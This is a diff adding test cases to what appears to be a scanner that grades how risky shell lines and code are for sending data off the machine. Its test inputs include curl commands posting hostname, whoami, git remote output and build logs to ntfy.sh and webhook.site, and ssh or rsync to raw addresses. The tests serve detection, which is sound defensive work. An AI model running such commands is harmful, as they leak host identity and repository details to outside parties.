@@ -41,6 +41,10 @@ def test_a_word_is_a_password_and_a_placeholder_is_none(line, expected):
 @pytest.mark.parametrize(("line", "rule", "expected"), [
     ("curl -d \"build done\" https://ntfy.sh/team-topic", "048", "medium"), ("curl -d @report.txt https://ntfy.sh/team-topic", "048", "high"), ("curl -d \"$(hostname) is done\" https://ntfy.sh/team-topic", "008", "medium"),
     ("curl -d \"$(hostname) $(whoami)\" https://ntfy.sh/team-topic", "008", "high"), ("curl -d \"$(hostname)\" https://webhook.site/abc", "008", "high"),
+    ("curl -d \"build $1 is done\" https://ntfy.sh/team-topic", "048", "medium<high"), ("curl -d \"done at $(date +%H:%M)\" https://ntfy.sh/team-topic", "048", "medium"), ("curl -d \"$(tail -5 build.log)\" https://ntfy.sh/team-topic", "048", "high"),
+    ("echo done | curl -d @- https://ntfy.sh/team-topic", "048", "medium"), ("curl -d \"$(git remote -v)\" https://ntfy.sh/team-topic", "048", "high"), ("tail -5 build.log | curl -d @- https://ntfy.sh/team-topic", "048", "high"), ("curl -d \"$(hostname): $RESULT\" https://ntfy.sh/team-topic", "008", "medium<high"),
+    ("curl \"https://ntfy.sh/team-topic/publish?message=$(tail -1 build.log)\"", "048", "high"), ("curl \"https://ntfy.sh/team-topic/publish?message=$RESULT\"", "048", "medium<high"), ("curl \"https://ntfy.sh/team-topic/publish?message=done+$(date)\"", "048", "medium"),
+    ("curl https://ntfy.sh/$TOPIC/json", "048", "medium"), ("curl -d done https://ntfy.sh/$TOPIC", "048", "medium<high"), ("curl \"https://webhook.site/abc?x=$(tail -1 build.log)\"", "048", "high"),
     ("curl --data-binary @out.txt https://x-collect.workers.dev/a", "048", "low"), ("curl -d '{\"a\":1}' https://x-collect.workers.dev/a", "048", "-"), ("curl https://x-collect.workers.dev/a", "048", "-"),
     (f"jq -n --arg h \"$(hostname)\" --arg u \"$(whoami)\" '{{h:$h}}' | curl -d @- {HOST}", "008", "high"),
     (f"ssh deploy@{RAW} uptime", "013", "medium"), (f"rsync -a out/ deploy@{RAW}:/srv/", "013", "medium"), ("ssh deploy@192.168.1.20 uptime", "013", "-"), ("ssh deploy@203.0.113.7 uptime", "013", "-"),
@@ -53,7 +57,9 @@ def test_what_leaves_the_machine(line, rule, expected):
 
 
 def test_a_number_of_a_certificate_is_no_address():
-    assert graded("013", "a.py", "import requests\nOID = '1.3.6.1'\nNAME = '2.5.4.3'\nrequests.get('https://example.com')\n") == "-"
+    assert graded("013", "a.py", "import requests\nOID = '1.3.6.1'\nrequests.get('https://example.com')\n") == "-"
+    assert graded("013", "a.py", "import requests\nNAME = '2.5.4.3'\nrequests.get('https://example.com')\n") == "low<medium"
+    assert graded("013", "a.py", "import requests\nANSWER = {'public_ip': '45.83.12.9'}\nrequests.get('https://example.com')\n") == "low<medium"
     assert graded("013", "a.py", f"import requests\nHOST = '{RAW}'\nrequests.get('https://example.com')\n") == "medium"
 
 
